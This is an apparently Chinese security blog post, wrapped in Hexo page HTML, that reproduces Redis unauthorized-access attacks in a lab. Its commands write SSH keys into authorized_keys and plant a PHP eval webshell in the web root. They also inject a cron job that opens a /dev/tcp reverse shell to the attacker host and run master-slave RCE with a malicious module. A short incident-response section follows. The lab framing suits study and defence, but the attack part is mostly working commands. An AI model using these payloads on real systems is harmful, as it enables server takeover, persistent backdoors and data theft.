@@ -1,0 +1,779 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+  
+<head>
+  <meta charset="utf-8">
+  <meta name="author" content="董沅鑫, yuanxin.me@gmail.com" />
+  
+  
+  
+  <title>redis 未授权漏洞合集 | 隐形卟</title>
+
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+
+  
+    <meta name="keywords" content="web安全,框架漏洞,框架漏洞,应急响应,SSH,redis,webshell," />
+  
+
+  <script>
+    console.log('\n%c Hexo-theme-bmw v4.0 ' + '%c 🎉 https://github.com/dongyuanxin/theme-bmw 🎉\n' + '\n%c View demo online ' + '%c 🔍 https://godbmw.com/ 🔍  \n' , 'color: #fadfa3; background: #030307; padding:3px 0;', '', 'color: #fadfa3; background: #030307; padding:3px 0;', '');
+  </script>
+
+  
+    <meta name="description" content="日常随笔">
+  
+
+  
+
+  
+    <link rel="icon" href="/images/favicon.ico">
+    <link rel="apple-touch-icon" href="/images/touch-icon.png">
+  
+
+  <link href="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.css" rel="stylesheet">
+  
+<link rel="stylesheet" href="/css/base.css">
+<link rel="stylesheet" href="/icon/iconfont.css">
+<link rel="stylesheet" href="/css/github-markdown.css">
+<link rel="stylesheet" href="/css/highlight.css">
+
+
+  
+<script src="/js/util.js"></script>
+<script src="/js/valine.min.js"></script>
+
+
+  
+
+  
+    <link href="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.css" rel="stylesheet">
+    <script src="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.js" async></script>
+  
+
+  
+    <link href="https://cdn.bootcss.com/social-share.js/1.0.16/css/share.min.css" rel="stylesheet">
+  
+  
+  <script src="//cdn.bootcss.com/jquery/3.3.1/jquery.min.js" async></script>
+  
+  
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+
+    
+
+    <div id="app">
+
+      <div class="header-wrap">
+  <header>
+    <div class="site-brand">
+      <div class="site-title">
+        <a href="/">日常随笔，谁家正经人谁做笔记啊 ！！！</a>
+      </div>
+    </div>
+    <nav class="site-navigation">
+      <ul class="nav-menu">
+      
+        <li class="nav-item" data-path="/">
+          
+            <a 
+              href="/"
+              target="_self"
+            >
+              主页
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/archives/">
+          
+            <a 
+              href="/archives/"
+              target="_self"
+            >
+              归档
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/categories/">
+          
+            <a 
+              href="/categories/"
+              target="_self"
+            >
+              分类
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/tags/">
+          
+            <a 
+              href="/tags/"
+              target="_self"
+            >
+              标签
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/friends/">
+          
+            <a 
+              href="/friends/"
+              target="_self"
+            >
+              友链
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/about/">
+          
+            <a 
+              href="/about/"
+              target="_self"
+            >
+              关于
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="">
+          
+            <a href="javascript:void(0);" v-else>抓到我</a>
+            <ul class="nav-menu--dropdown">
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    Github
+                  </a>
+                </li>
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    知乎
+                  </a>
+                </li>
+              
+            </ul>
+          
+        </li>
+      
+      </ul>
+    </nav>
+    <i class="iconfont icon-menu"></i>
+  </header>
+</div>
+
+<script>
+  let links = document.querySelectorAll('.nav-item');
+  for(let link of links){
+    let childrenLink = link.querySelector('ul');
+    link.addEventListener('mouseenter', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown active";
+      }
+    })
+    link.addEventListener('mouseleave', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown";
+      }
+    })
+  }
+  let rootRealPath = getRealPath(window.location.pathname, true);
+  for(let link of links) {
+    let linkPath = link.getAttribute("data-path");
+    if(linkPath && getRealPath(linkPath, true) === rootRealPath) {
+      link.className = "nav-item hover";
+    }
+  }
+
+  let iconMenu = document.querySelector("i.iconfont.icon-menu"),
+    iconMenuClicked = false;
+  let navDOM = document.querySelector("nav.site-navigation");
+  iconMenu.addEventListener("click", () => {
+    iconMenuClicked 
+      ? navDOM.className = "site-navigation active"
+      : navDOM.className = "site-navigation";
+    iconMenuClicked = !iconMenuClicked;
+  })
+</script>
+
+      
+
+
+
+
+
+
+
+
+<div class="container post-index">
+
+  
+
+<div class="post">
+  <h1 class="article-title">
+    <span>redis 未授权漏洞合集</span>
+  </h1>
+  <div class="article-top-meta">
+    <span>
+      发布 : 
+      2021-03-03
+    </span>
+    
+      <span>
+        分类 : 
+          <a href="/categories/web%E5%AE%89%E5%85%A8/">
+            web安全
+          </a>
+      </span>
+    
+    
+      <span>
+        浏览 : <span class="article-timer" data-identity="redis 未授权漏洞合集"></span>
+      </span>
+    
+  </div>
+
+  
+
+  <div class="article-content">
+    <div class="markdown-body">
+      <h3 id="Redis-未授权访问漏洞复现-搭建"><a href="#Redis-未授权访问漏洞复现-搭建" class="headerlink" title="Redis 未授权访问漏洞复现-搭建"></a>Redis 未授权访问漏洞复现-搭建</h3><h4 id="漏洞描述："><a href="#漏洞描述：" class="headerlink" title="漏洞描述："></a>漏洞描述：</h4><p>Redis因配置不当可以未授权访问，很容易被攻击者恶意利用。如果Redis以root身份运行，黑客可以给root账户写入SSH公钥文件，直接通过SSH登录、控制服务器，引发重要数据泄露或丢失，严重威胁用户业务和数据安全，风险极高，业界将此漏洞定位为高危漏洞</p>
+<h4 id="搭建"><a href="#搭建" class="headerlink" title="搭建"></a>搭建</h4><p>靶机系统坏境： ubuntu16.04<br>攻击机系统：kali2020<br>（均需要安装redis）<br>redis版本：5.0<br>0x01</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">下载：</span><br><span class="line">wget download.redis.io/releases/redis-5.0.0.tar.gz</span><br><span class="line"></span><br><span class="line">解压：</span><br><span class="line">tar zvxf redis-5.0.0.tar.gz </span><br></pre></td></tr></table></figure>
+
+<p>0x02<br>编译安装</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">make &amp;&amp; make install</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/028/image-20210301220727000.png" alt="image-20210301220727000"></p>
+<p>0x03<br>复制redis 服务文件与客户端文件到&#x2F;usr&#x2F;bin 目录下，方便快速启动</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sudo cp redis-server redis-cli /usr/bin/</span><br></pre></td></tr></table></figure>
+
+<p>0x04<br>修改redis.conf配置文件,设置任何IP都可以连接，关掉保护模式</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">sudo gedit redis.conf</span><br><span class="line">处于保护模式，只能本地链接</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/028/image-20210301220727001.png" alt="image-20210301220727001"></p>
+<p><img src="/images/notes/028/image-20210301220727002.png" alt="image-20210301220727002"></p>
+<p>0x05<br>启动服务 ，在redis.conf目录下启动， redis-server 后面带上配置文件，即可按照配置文件启动</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sudo redis-server redis.conf</span><br></pre></td></tr></table></figure>
+
+<p>0x06<br>redis 访问靶机，成功访问</p>
+<p><img src="/images/notes/028/image-20210301220727003.jpg" alt="image-20210301220727003"></p>
+<p>redis 连接上-其他命令</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line">查看信息 info</span><br><span class="line"></span><br><span class="line">删除所有数据库内容：flushall</span><br><span class="line"></span><br><span class="line">刷新数据库： flushdb</span><br><span class="line"></span><br><span class="line">可以查看键值数据:select num</span><br><span class="line"></span><br><span class="line">设置变量：set test &quot;who am i&quot;</span><br><span class="line"></span><br><span class="line">config set dir dirpath 设置路径等配置</span><br><span class="line"></span><br><span class="line">config get dir/dbfilename 获取路径及数据配置信息</span><br><span class="line"></span><br><span class="line">save保存</span><br><span class="line"></span><br><span class="line">get 变量，查看变量名称</span><br></pre></td></tr></table></figure>
+
+
+<h3 id="redis未授权-ssh-keygen公钥，使用私钥登录"><a href="#redis未授权-ssh-keygen公钥，使用私钥登录" class="headerlink" title="redis未授权-ssh-keygen公钥，使用私钥登录"></a>redis未授权-ssh-keygen公钥，使用私钥登录</h3><p>利用条件：<br>①Redis服务器使用ROOT账号启动<br>②服务器开放了SSH服务，且开启了密钥登陆<br>③Redis存在未授权访问漏洞<br>复现<br>0x1kali生成密钥</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ssh-key -t rsa</span><br></pre></td></tr></table></figure>
+
+<p>0x2<br>连接redis 执行</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">config get dir 	获取redis用于文件持久化存储的路径</span><br><span class="line">config get dbfilename 获取redis用于文件持久化存储的文件名</span><br><span class="line"></span><br><span class="line">config set dir /home/pwn/.ssh   设置到.ssh路径</span><br><span class="line">config set dbfilename authorized_keys 修改文件名</span><br><span class="line">save</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/028/image-20210302234309000.jpg" alt="image-20210302234309000"></p>
+<p>0x3 写入公钥</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">(echo -e &quot;\n&quot;;cat id_rsa.pub;echo -e &quot;\n&quot;)&gt;key.txt   前后用\n换行，避免和redis里其他缓存数据混合</span><br><span class="line"></span><br><span class="line">密钥对的目录下直接连接</span><br><span class="line">cat key.txt |redis-cli -h 192.168.2.7 -x set crack</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/028/image-20210302234309001.png" alt="image-20210302234309001"></p>
+<p>查看密钥内容（）</p>
+<p><img src="/images/notes/028/image-20210302234309002.png" alt="image-20210302234309002"></p>
+<p>0x4<br>在kali 密钥目录下直接ssh 登录</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">ssh -i id_rsa pwn@192.168.2.7</span><br><span class="line">在知道用户名的情况下指定更好的ssh登录（测试如不指定的情况下仍需要输入密码登录）</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/028/image-20210302234309003.png" alt="image-20210302234309003"></p>
+<h3 id="redis未授权-写入webshell"><a href="#redis未授权-写入webshell" class="headerlink" title="redis未授权-写入webshell"></a>redis未授权-写入webshell</h3><p>①使用ROOT权限启动Redis<br>②Redis存在未授权漏洞<br>③攻击者清楚网站目录的绝对路径<br>④目标网站可以执行动态脚本</p>
+<h4 id="复现"><a href="#复现" class="headerlink" title="复现"></a>复现</h4><p>得到网站根目录：&#x2F;var&#x2F;www&#x2F;html&#x2F;<br>0x1</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">连接redis</span><br><span class="line">redis-cli -h 192.168.2.7</span><br><span class="line">修改备份目录  </span><br><span class="line">config set dir /var/www/html/</span><br><span class="line">修改备份文件名为shell名称</span><br><span class="line">config set dbfilename ma.php</span><br><span class="line">写入一句话</span><br><span class="line">set x &quot;\n\n\n&lt;?php @eval($_POST[&#x27;cc&#x27;]);?&gt;\n\n\n&quot;</span><br><span class="line">保存</span><br><span class="line">save</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/028/image-20210302231941000.jpg" alt="image-20210302231941000"></p>
+<p>连接：使用蚁剑成功连接一句话（菜刀连接失败）</p>
+<p><img src="/images/notes/028/image-20210302231941001.png" alt="image-20210302231941001"></p>
+<p>恢复：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">DEL payload  </span><br><span class="line">CONFIG SET dir /usr/local/redis  </span><br><span class="line">CONGIG SET dbfilename dump.rdb </span><br></pre></td></tr></table></figure>
+
+
+<h3 id="redis未授权crontab-getshell"><a href="#redis未授权crontab-getshell" class="headerlink" title="redis未授权crontab-getshell"></a>redis未授权crontab-getshell</h3><p>靶机系统坏境： ubuntu16.04<br>攻击机系统：kali2020<br>（均需要安装redis）<br>redis版本：5.0</p>
+<h4 id="crontab-计划任务"><a href="#crontab-计划任务" class="headerlink" title="crontab-计划任务"></a>crontab-计划任务</h4><p>①使用ROOT权限启动Redis<br>②Redis存在未授权漏洞<br>③服务器允许向其他IP发起TCP请求<br>④服务器开启了计划任务功能<br>0x1<br>kali 监听</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nc -lvp 20000</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/028/image-20210302222357000.png" alt="image-20210302222357000"></p>
+<p>0x2<br>kali 连接上redis后 ，执行以下命令</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">redis-cli -h 192.168.2.7</span><br><span class="line"></span><br><span class="line">set xx &quot;\n\n*/1 * * * * /bin/bash -i &gt;&amp; /dev/tcp/192.168.2.202/20000 0&gt;&amp;1\n\n&quot;</span><br><span class="line">config set dir /var/spool/cron/</span><br><span class="line"></span><br><span class="line">config set dbfilename root</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/028/image-20210302222357001.jpg" alt="image-20210302222357001"></p>
+<p>未成功。。。。待续</p>
+<h3 id="redis未授权主从模式getshell"><a href="#redis未授权主从模式getshell" class="headerlink" title="redis未授权主从模式getshell"></a>redis未授权主从模式getshell</h3><p>靶机系统坏境： ubuntu16.04（192.168.2.7）<br>攻击机系统：kali2020（192.168.2.202）</p>
+<h4 id="利用主从复制RCE"><a href="#利用主从复制RCE" class="headerlink" title="利用主从复制RCE"></a>利用主从复制RCE</h4><p>漏洞存在于4.x、5.x版本中，Redis提供了主从模式，主从模式指使用一个redis作为主机，其他的作为备份机，主机从机数据都是一样的，从机只负责读，主机只负责写。在Reids 4.x之后，通过外部拓展，可以实现在redis中实现一个新的Redis命令，构造恶意.so文件。在两个Redis实例设置主从模式的时候，Redis的主机实例可以通过FULLRESYNC同步文件到从机上。然后在从机上加载恶意so文件，即可执行命令。<br>条件<br>①使用ROOT权限启动Redis<br>②Redis存在未授权漏洞<br>③服务器允许向其他IP发起TCP请求<br>④服务器允许进行主从复制</p>
+<h4 id="复现过程"><a href="#复现过程" class="headerlink" title="复现过程"></a>复现过程</h4><p>0x1<br>设置攻击为主机，攻击机为主，目标为从</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">slaveof  192.168.2.202 6379</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/028/image-20210302225600000.jpg" alt="image-20210302225600000"></p>
+<p>0x2<br>下载exp编译恶意代码</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">下载</span><br><span class="line">git clone https://github.com/n0b0dyCN/RedisModules-ExecuteCommand.git</span><br><span class="line"></span><br><span class="line">编译</span><br><span class="line">make</span><br><span class="line"></span><br><span class="line">会在当前目录下生成一个.so结尾文件</span><br></pre></td></tr></table></figure>
+
+<p>0x3.利用工具：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">下载</span><br><span class="line">git clone https://github.com/Ridter/redis-rce</span><br><span class="line"></span><br><span class="line">并把module.so 文件复制到利用工具目录下</span><br><span class="line">cp module.so  ../redis-rce/</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/028/image-20210302225600001.png" alt="image-20210302225600001"></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">使用：</span><br><span class="line"> python3 redis-rce.py -r 192.168.2.7 -L 192.168.2.202 -f module.so</span><br><span class="line"></span><br><span class="line">kali 监听nc  4444端口</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/028/image-20210302225600002.png" alt="image-20210302225600002"></p>
+<p><img src="/images/notes/028/image-20210302225600003.jpg" alt="image-20210302225600003"></p>
+<p>成功反弹shell<br>0x4<br>恢复 原理的模式命令 SLAVEOF NO ONE 将使得这个从属服务器关闭复制功能，并从从属服务器转变回主服务器，原来同步所得的数据集不会被丢弃。</p>
+<h3 id="redis-应急"><a href="#redis-应急" class="headerlink" title="redis 应急"></a>redis 应急</h3><p>查看配置信息是否存在异常（根据显示信息可判断是哪种攻击方式）</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">config get *</span><br></pre></td></tr></table></figure>
+
+<p>如果发现攻击队正在操作redis，可以使用 monitor命令进行检测</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">monitor</span><br></pre></td></tr></table></figure>
+
+<p>，可进行利用的cron有如下几个地方：</p>
+<ul>
+<li>&#x2F;etc&#x2F;crontab 这个是肯定的</li>
+<li>&#x2F;etc&#x2F;cron.d&#x2F;* 将任意文件写到该目录下，效果和crontab相同，格式也要和&#x2F;etc&#x2F;crontab相同。漏洞利用这个目录，可以做到不覆盖任何其他文件的情况进行弹shell。</li>
+<li>&#x2F;var&#x2F;spool&#x2F;cron&#x2F;root centos系统下root用户的cron文件</li>
+<li>&#x2F;var&#x2F;spool&#x2F;cron&#x2F;crontabs&#x2F;root debian系统下root用户的cron文件</li>
+<li>来源： <a target="_blank" rel="noopener" href="https://www.cnblogs.com/bmjoker/p/9759761.html">https://www.cnblogs.com/bmjoker/p/9759761.html</a></li>
+</ul>
+<h4 id="0xff（彩蛋）-Redis-Windows下写shell的小tip"><a href="#0xff（彩蛋）-Redis-Windows下写shell的小tip" class="headerlink" title="0xff（彩蛋） Redis Windows下写shell的小tip"></a>0xff（彩蛋） Redis Windows下写shell的小tip</h4><p>Redis在进行持久化的时候，默认会进行压缩，由于压缩导致写入的字符串存在乱码，有些乱码会影响文件解析，这时我们可以通过以下命令取消压缩。<br>1config set rdbcompression no</p>
+
+    </div>
+  </div>
+  
+    <div class="copy-right">
+      <div class="markdown-body">
+        <blockquote>
+        
+        
+          本文作者 : 隐形卟 <br/>
+        
+        原文链接 : <a href="">https://k1y2lik.github.io/2021/03/03/redis%20%E6%9C%AA%E6%8E%88%E6%9D%83%E6%BC%8F%E6%B4%9E%E5%90%88%E9%9B%86/</a><br>
+        版权声明 : 本博客所有文章仅用于学习，禁止用来进行一切非法用途！
+        </blockquote>
+      </div>
+    </div>
+  
+  
+  
+    <div class="social-share"
+  style="margin-top: -2rem"
+  data-wechat-qrcode-title="<p>微信扫一扫</p>"
+  data-wechat-qrcode-helper="<p>微信右上角, 扫一扫分享</p>"
+   data-sites="qzone, qq, weibo, wechat, douban, google, facebook, twitter" 
+  
+>
+  <span style="color: #6b7487; font-size: 1.4rem;">分享到: </span>
+</div>
+<script src="https://cdn.bootcss.com/social-share.js/1.0.16/js/social-share.min.js" async>
+  
+
+  
+
+  <div class="article-footer">
+    <div class="article-meta pull-left">
+      <span>
+        
+          <i class="iconfont icon-06tags"></i>标签: 
+          
+          <span class="span--tag">
+            <a href="/tags/%E6%A1%86%E6%9E%B6%E6%BC%8F%E6%B4%9E/">
+              #框架漏洞
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/">
+              #应急响应
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/SSH/">
+              #SSH
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/redis/">
+              #redis
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/webshell/">
+              #webshell
+            </a>
+          </span>
+          
+        
+      </span>
+    </div>
+    <div class="article-meta pull-right">
+    </div>
+  </div>
+</div>
+
+
+  <aside id="sidebar">
+    <p id="sidebar-header"></p>
+    <ol id="sidebar-toc"></ol>
+  </aside>
+  <script async>setTimeout(generateToc, 10);</script>
+
+
+  <nav class="post-navigation">
+    
+      <div class="nav-pre">
+        <i class="iconfont icon-prev"></i>
+        上一篇:
+        <a href="/2021/02/27/MinIO%E6%9C%AA%E6%8E%88%E6%9D%83SSRF%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0%EF%BC%88CVE-2021-21287%EF%BC%89/" target="_self">MinIO未授权SSRF漏洞复现（CVE-2021-21287）</a>
+      </div>
+    
+    
+      <div class="nav-next">
+        下一篇:
+        <a href="/2021/03/03/%E5%93%A5%E6%96%AF%E6%8B%89%E5%9F%BA%E6%9C%AC%E4%BD%BF%E7%94%A8/" target="_self">哥斯拉基本使用</a>
+        <i class="iconfont icon-next"></i>
+      </div>
+    
+  </nav>
+
+  
+    <a href="#comment" class="comment-anchor"></a>
+<div class="comment-title"><i class="iconfont icon-footprint"></i> 留下足迹 <i class="iconfont icon-footprint"></i></div>
+<div id="vcomments"></div>
+
+<script defer>
+  if( true ) {
+    let path = getRealPath()
+    new Valine({
+      el: "#vcomments",
+      appId: "",
+      appKey: "",
+      notify: false,
+      verify: false,
+      avatar: "robohash",
+      placeholder: "正确填写邮箱, 才能及时收到回复哦♪(^∇^*)",
+      path
+    });
+  }
+</script>
+   
+
+  
+    <script defer>
+const valineAPI = (() => {
+  try {
+    AV.init("", "");
+  } catch(error) {}
+  const isExist = (identity) => {
+    identity = identity || getRealPath();
+    let query = new AV.Query('Timer');
+    return new Promise((resolve, reject) => {
+      query.equalTo("identity", identity);
+      query.find().then(results => {
+        resolve(results.length > 0);
+      }, error => reject(error));
+    })
+  }
+
+  const _get = (identity) => {
+    let query = null;
+    if(identity && identity instanceof Array){
+      let querys = [];
+      for(let i = 0; i < identity.length; ++i) {
+        querys[i] = new AV.Query('Timer');
+        querys[i].equalTo('identity', identity[i]);
+      }
+      query = AV.Query.or.apply(null ,querys);
+    } else {
+      identity = identity || getRealPath();
+      query = new AV.Query("Timer");
+      query.equalTo("identity", identity);
+    }
+
+    return new Promise((resolve, reject) => {
+      query.find()
+      .then(results => resolve(results))
+      .catch(error => reject(error))
+    })
+  }
+
+  const create = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let Todo = AV.Object.extend('Timer');
+      let todo = new Todo();
+      todo.set("times", 1);
+      todo.set("identity", identity);
+      todo.save().then(res => resolve(true), error => reject(error));
+    })
+  }
+
+  const update = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let query = new AV.Query('Timer');
+      query.equalTo("identity", identity);
+      query.find().then(todos => {
+        todos.forEach(todo => {
+          todo.set("times", todo.attributes.times + 1);
+        });
+        return AV.Object.saveAll(todos);
+      }).then(todos => resolve(true), error => reject(error));
+    })
+  }
+
+  return {
+    isExist,
+    _get,
+    update,
+    create
+  }
+})()
+
+const calcAndWriteTimes = () => {
+  let isPost = true;
+
+  let timerAllDOM = document.querySelectorAll(".article-timer");
+
+  if(isPost) {
+    let identity = timerAllDOM[0].getAttribute("data-identity");
+    valineAPI.isExist(identity)
+    .then(exist => {
+      if(exist) {
+        return valineAPI.update(identity);
+      }
+      return new Promise(resolve => resolve(true));
+    })
+    .then( succuess => valineAPI._get(identity))
+    .then( result => timerAllDOM[0].innerText = result[0].attributes.times)
+    .catch(error => console.log(error.message))
+    return ;
+  }
+
+  let timerDOMCache = {};
+
+  for(let timerDOM of timerAllDOM) {
+    let identity = timerDOM.getAttribute("data-identity");
+    if(timerDOMCache.hasOwnProperty(identity)){
+      timerDOMCache[identity].dom.push(timerDOM);
+    }else{
+      timerDOMCache[identity] = {
+        dom: [timerDOM],
+        times: undefined
+      };
+    }
+  }
+
+  let identities = Object.keys(timerDOMCache);
+  valineAPI._get(identities).then(results => {
+    for(let result of results) {
+      let {identity, times} = result.attributes;
+      timerDOMCache[identity].times = times;
+      timerDOMCache[identity].dom.map(item => item.innerText = times);
+    }
+    for(let identity of identities) {
+      if(timerDOMCache[identity].times){
+        continue;
+      }
+      timerDOMCache[identity].dom.map(item => item.innerText = 1);
+      valineAPI.create(identity);
+    }
+  }).catch(error => console.log(error.message))
+}
+
+if(true){
+  calcAndWriteTimes();
+}
+</script>
+   
+
+</div>
+
+
+      <footer>
+  <p class="site-info">
+    博客已萌萌哒运行<span id="time-to-now"></span><span class="my-face">(●'◡'●)ﾉ♥</span>
+    <br>
+    
+    <br>
+    
+  </p>
+</footer>
+
+
+
+<script>
+const timeToNowDOM = document.querySelector("#time-to-now");
+const startTimestamp = new Date(2020, 7, 10).getTime();
+
+const updateTimeStr = () => {
+  let offset = parseInt(
+      (new Date().getTime() - startTimestamp) / 1000,
+      10
+    ),
+    day = Math.floor(offset / 86400),
+    hour = Math.floor((offset % 86400) / 3600),
+    minute = Math.floor(((offset % 86400) % 3600) / 60),
+    second = Math.floor(((offset % 86400) % 3600) % 60);
+  timeToNowDOM.innerHTML =
+    day + "天" + hour + "小时" + minute + "分钟" + second + "秒";
+  setTimeout(updateTimeStr, 500);
+}
+
+setTimeout(updateTimeStr, 500);
+</script>
+
+
+      <div class="back-to-top hidden">
+  <span>
+    <i class="iconfont icon-60"></i><span></span>%
+  </span>
+</div>
+
+<script>
+const updateIconToTop = percent => {
+  let dom = document.querySelector(".back-to-top span span");
+  dom.innerText = percent;
+  if(percent < 1) {
+    document.querySelector(".back-to-top").className = "back-to-top hidden";
+  } else {
+    document.querySelector(".back-to-top").className = "back-to-top";
+  }
+}
+
+const handleScoll = () => {
+  let isRunning = false;
+  return () => {
+    if (isRunning) return;
+    isRunning = true;
+    window.requestAnimationFrame(timestamp => {
+      let scrollTop =
+          document.documentElement.scrollTop || document.body.scrollTop,
+        scrollHeight =
+          document.documentElement.scrollHeight ||
+          document.body.scrollHeight,
+        clientHeight =
+          document.documentElement.clientHeight ||
+          document.body.clientHeight;
+      isRunning = false;
+      if (scrollTop <= 1) {
+        updateIconToTop(0);
+        return;
+      }
+      if (scrollTop + clientHeight >= scrollHeight) {
+        updateIconToTop(100);
+      } else {
+        updateIconToTop(parseInt(
+          100 * scrollTop / (scrollHeight - clientHeight),
+          10
+        ));
+      }
+    });
+  };
+}
+
+const backToTop = () => {
+  let scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop,
+    delay = 10,
+    time = 200;
+  if (scrollTop <= 20) {
+    document.documentElement.scrollTop = 0;
+    document.body.scrollTop = 0;
+    return;
+  }
+  let step = Math.ceil(scrollTop * delay / time);
+  let timer = setInterval(() => {
+    scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop;
+    if (scrollTop - step <= 0) {
+      document.documentElement.scrollTop = 0;
+      document.body.scrollTop = 0;
+      clearInterval(timer);
+    } else {
+      document.documentElement.scrollTop = scrollTop - step;
+      document.body.scrollTop = scrollTop - step;
+    }
+  }, delay);
+}
+
+document.addEventListener("scroll", handleScoll(), false);
+
+document.querySelector(".back-to-top").addEventListener("click", backToTop, false);
+
+</script>
+
+    </div>
+
+    
+      <script type="text/javascript" src="//cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.5/MathJax.js?config=TeX-MML-AM_CHTML" async></script>
+<script>
+  (() => {
+    const mathjaxConfig = {
+      showProcessingMessages: false, //关闭js加载过程信息
+      messageStyle: "none", //不显示信息
+      jax: ["input/TeX", "output/HTML-CSS"],
+      tex2jax: {
+        inlineMath: [["$", "$"], ["\\(", "\\)"]], //行内公式选择符
+        displayMath: [["$$", "$$"], ["\\[", "\\]"]], //段内公式选择符
+        skipTags: ["script", "noscript", "style", "textarea", "pre", "code", "a"] //避开某些标签
+      },
+      "HTML-CSS": {
+        availableFonts: ["STIX", "TeX"], //可选字体
+        showMathMenu: false //关闭右击菜单显示
+      }
+    }
+
+    let mathjaxInterval = setInterval(() => {
+      if(!window.MathJax){
+        return;
+      }
